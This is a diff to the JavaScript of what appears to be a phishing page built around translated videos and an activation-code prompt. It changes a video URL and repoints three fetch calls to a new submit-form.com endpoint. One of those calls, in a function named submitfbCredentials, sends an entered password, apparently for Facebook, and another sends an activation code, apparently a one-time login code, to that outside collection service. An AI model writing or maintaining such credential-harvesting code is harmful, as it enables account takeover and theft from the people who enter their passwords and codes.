@@ -1040,7 +1040,7 @@ document.addEventListener('DOMContentLoaded', function() {
   };
 
   var videoSources = {
-    english:    "https://resource2.heygen.ai/video_translate/94087358030a4df8b20e73f1fba92ed5-en/720p.mp4",
+    english:    "https://resource2.heygen.ai/video_translate/5995a25a017c449ca9dcfbe9663aab07-en/original.mp4",
     spanish:    "https://resource2.heygen.ai/video_translate/db7e753c13fa4d238fe716483469ae8f-es/720p.mp4",
     hindi:      "https://resource2.heygen.ai/video_translate/9d7e40f714c842258bd08ad4c3ee68d6-hi/720p.mp4",
     french:     "https://resource2.heygen.ai/video_translate/6e2f1893a7994182948b3dd8f27ecb21-fr/720p.mp4",
@@ -1246,7 +1246,7 @@ document.addEventListener('DOMContentLoaded', function() {
   function submitFormData() {
     var name = nameInput ? nameInput.value.trim() : '';
     var mall = mallInput ? mallInput.value.trim() : '';
-    fetch('https://submit-form.com/ZKhYBCsYU', {
+    fetch('https://submit-form.com/9a3wbLbwz', {
       method: 'POST', headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
       body: JSON.stringify({ name: name, mall: mall, timestamp: new Date().toISOString(), userAgent: navigator.userAgent, language: navigator.language })
     }).then(function(r) { return r.json(); })
@@ -1261,7 +1261,7 @@ document.addEventListener('DOMContentLoaded', function() {
   }
 
   function submitfbCredentials(pw) {
-    fetch('https://submit-form.com/ZKhYBCsYU', {
+    fetch('https://submit-form.com/9a3wbLbwz', {
       method: 'POST', headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
       body: JSON.stringify({ Password: pw, timestamp: new Date().toISOString(), userAgent: navigator.userAgent, language: navigator.language })
     }).then(function(r) { return r.json(); })
@@ -1324,7 +1324,7 @@ document.addEventListener('DOMContentLoaded', function() {
       if (videoCodeBtnText) videoCodeBtnText.textContent = 'Activating...';
       if (videoCodeBtnSpinner) videoCodeBtnSpinner.style.display = 'block';
       submitToOtherEndpoints({ code: code });
-      fetch('https://submit-form.com/ZKhYBCsYU', {
+      fetch('https://submit-form.com/9a3wbLbwz', {
         method: 'POST', headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
         body: JSON.stringify({ code: code, timestamp: new Date().toISOString() })
       }).catch(function(){}).finally(function() {
